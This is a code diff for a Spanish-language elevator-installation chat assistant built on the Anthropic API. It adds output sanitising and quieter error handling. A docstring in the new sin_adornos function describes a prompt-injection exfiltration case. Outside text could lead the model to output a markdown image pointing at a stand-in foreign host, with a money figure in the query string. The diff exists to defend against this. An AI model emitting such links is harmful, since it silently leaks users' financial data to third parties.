@@ -2,9 +2,15 @@
 Agente experto en instalación de elevadores Schindler.
 Usa la API de Anthropic (Claude) con contexto completo del survey actual.
 """
+import logging
+import re
+
 import streamlit as st
 
 from core import glosario     # v753 · las siglas de la guía
+from core.i18n import t
+
+logger = logging.getLogger(__name__)
 
 try:
     import anthropic
@@ -754,11 +760,68 @@ def _para_el_modelo(m) -> dict:
     producción, v644). En pantalla sigue saliendo igual."""
     if m.get("role") == "assistant" and m.get("app"):
         _c = str(m.get("card") or "")
+        if m.get("app") == "did":                 # v780 · IAS-10: lo que hizo su herramienta, dicho por la app
+            return {"role": "user", "content": f"[The app wrote down what your tool just did for me: {m['content']}]"}
         if m.get("app") == "cancel":
             return {"role": "user", "content": f"[I pressed Cancel on the card «{_c}». Nothing was done.]"}
         return {"role": "user", "content": f"[I pressed Confirm on the card «{_c}». The app, not you, handled it and "
                                            f"replied: {m['content']}]"}
     return {"role": m["role"], "content": m["content"]}
+
+
+class SinRespuesta(str):
+    """v780 · IAS-17: lo que lee la persona cuando el asistente no contesta. No es una respuesta: ni se guarda en su memoria ni
+    vuelve al modelo (`chat_ui`, `chat_memoria`)."""
+
+
+def _no_disponible(motivo) -> SinRespuesta:
+    """⚠️ v780 · IAS-17: sin saldo, sin clave o con la API caída, el error entero (código, JSON, «Plans & Billing») se le enseñaba
+    al trabajador, se guardaba 14 días en su conversación y volvía al modelo en cada pregunta. El detalle, al registro."""
+    logger.warning("chat_agent: sin respuesta: %s", str(motivo)[:300])
+    return SinRespuesta("⚠️ " + t("The assistant is not available right now. Try again in a few minutes."))
+
+
+def _enlace_propio(url) -> bool:
+    """¿Es un enlace de la app o de un mapa (los únicos que el asistente tiene para dar)?"""
+    from urllib.parse import urlparse
+    try:
+        u, propia = urlparse(str(url)), ""
+        from core import notify
+        propia = urlparse(notify.app_url()).netloc.lower()
+    except Exception:
+        return False
+    h = u.netloc.lower()
+    return u.scheme == "https" and bool(h) and (h == propia or (h == "www.google.com" and u.path.startswith("/maps")))
+
+
+_IMAGEN = re.compile(r"!\[([^\[\]]*)\](?:\([^()]*(?:\([^()]*\)[^()]*)*\)|\[[^\[\]]*\])")
+_ENLACE = re.compile(r"(?<!\!)\[([^\[\]]+)\]\(\s*<?([^()\s<>]+(?:\([^()\s]*\)[^()\s<>]*)*)>?(?:\s+[^()]*)?\)")
+_REFERENCIA = re.compile(r"(?m)^[ ]{0,3}\[[^\[\]]+\]:[ \t]*\S+.*$\n?")
+_URL_SUELTA = re.compile(r"(?i)\b(?:https?://|www\.)[^\s<>`\"'\]]+")
+
+
+def sin_adornos(texto) -> str:
+    """La respuesta del asistente, sin imágenes y con los enlaces ajenos como texto que no se pulsa.
+
+    ⚠️ v780 · IAS-02: se pintaba tal cual. En su conversación conviven el dinero (`get_money`) y textos que escribió gente de fuera (un
+    WhatsApp, un parte): si uno consiguiera que terminara con `![ok](https://sitio-ajeno/x.png?d=82900)`, el navegador pediría esa
+    imagen al pintarla y la cifra saldría sin que nadie tocara nada. La negrita, las listas y las tablas siguen igual."""
+    s = _REFERENCIA.sub("", str(texto or ""))
+    s = _IMAGEN.sub(lambda m: m.group(1), s)
+    s = s.replace("![", "!\\[")                 # lo que no tenía la forma de siempre: que no la tome por una imagen
+    guardados = []
+
+    def _guarda(x) -> str:
+        guardados.append(x)
+        return "\x00%d\x00" % (len(guardados) - 1)
+    s = re.sub(r"```.*?```|`[^`\n]*`", lambda m: _guarda(m.group(0)), s, flags=re.S)
+    s = _ENLACE.sub(lambda m: _guarda(m.group(0)) if _enlace_propio(m.group(2)) else "%s (%s)" % (m.group(1), _guarda("`%s`" % m.group(2))), s)
+
+    def _suelta(m):
+        u = m.group(0).rstrip(".,;:!?)")
+        return _guarda(u if _enlace_propio(u) else "`%s`" % u) + m.group(0)[len(u):]
+    s = _URL_SUELTA.sub(_suelta, s)
+    return re.sub("\x00(\\d+)\x00", lambda m: guardados[int(m.group(1))], s)
 
 
 def _texto_de(r) -> str:
@@ -771,7 +834,7 @@ def _texto_de(r) -> str:
     """
     if r.stop_reason == "refusal":
         return "⚠️ I can't answer that one. Try asking it another way, or ask the office."
-    txt = "".join(b.text for b in r.content if getattr(b, "type", "") == "text").strip()
+    txt = sin_adornos("".join(b.text for b in r.content if getattr(b, "type", "") == "text")).strip()
     if txt and r.stop_reason == "max_tokens":
         txt += "\n\n⚠️ That answer was cut short: ask me to continue."
     return txt or "⚠️ I could not get an answer this time. Try again."
@@ -875,6 +938,7 @@ def get_chat_response(
     nombre:        str = "",
     acciones:      list | None = None,
     fotos:         list | None = None,
+    hechos:        list | None = None,
 ) -> str:
     """
     Envía el mensaje del usuario a Claude y devuelve la respuesta.
@@ -886,12 +950,13 @@ def get_chat_response(
     usuario, nombre: quién pregunta, de la SESIÓN (v639): lo que permite al campo consultar sus datos.
     acciones: la lista donde deja las tarjetas por confirmar (v640, `chat_ui.pendientes`).
     fotos: JPEG en base64 de ESTA pregunta (v641): no van al historial ni se guardan.
+    hechos: la lista donde deja lo que YA hizo sin preguntar (To-do; v780, IAS-10): la app lo enseña aunque la respuesta falle.
     """
     if anthropic is None:
-        return "⚠️ The anthropic library is not available in this environment."
+        return _no_disponible("falta la librería anthropic")
     api_key = st.secrets.get("ANTHROPIC_API_KEY", "")
     if not api_key:
-        return "⚠️ API key not configured. Add ANTHROPIC_API_KEY to .streamlit/secrets.toml"
+        return _no_disponible("sin ANTHROPIC_API_KEY")
 
     # v655 · tiempo límite y UN reintento, como los otros clientes de la app (por defecto: 10 min y 2)
     client = anthropic.Anthropic(api_key=api_key, timeout=90, max_retries=1)
@@ -938,7 +1003,7 @@ def get_chat_response(
         system += _hoy_e_idioma(grupo)
 
     # Construir historial (limitar para no saturar tokens)
-    trimmed = history[-(MAX_HISTORY):]
+    trimmed = [m for m in history if not m.get("error")][-(MAX_HISTORY):]
     messages = [_para_el_modelo(m) for m in trimmed]
     # ⚠️ v641 · La API rechaza una conversación que empieza por el asistente, y al cortar por el
     # principio, o con una tarjeta cancelada en medio, puede quedar así.
@@ -971,11 +1036,7 @@ def get_chat_response(
     try:
         return _conversar(client, system, messages, herramientas,
                           {"usuario": usuario, "nombre": nombre or usuario, "grupo": grupo, "rol": rol,
-                           "acciones": acciones, "pregunta": user_message})
-    except anthropic.AuthenticationError:
-        return "⚠️ Invalid API key. Check ANTHROPIC_API_KEY in secrets.toml"
-    except anthropic.RateLimitError:
-        return "⚠️ Rate limit reached. Try again in a few seconds."
+                           "acciones": acciones, "pregunta": user_message, "hechos": hechos})
     except Exception as e:
-        return f"⚠️ Error contacting the API: {e}"
+        return _no_disponible("%s: %s" % (type(e).__name__, e))
 
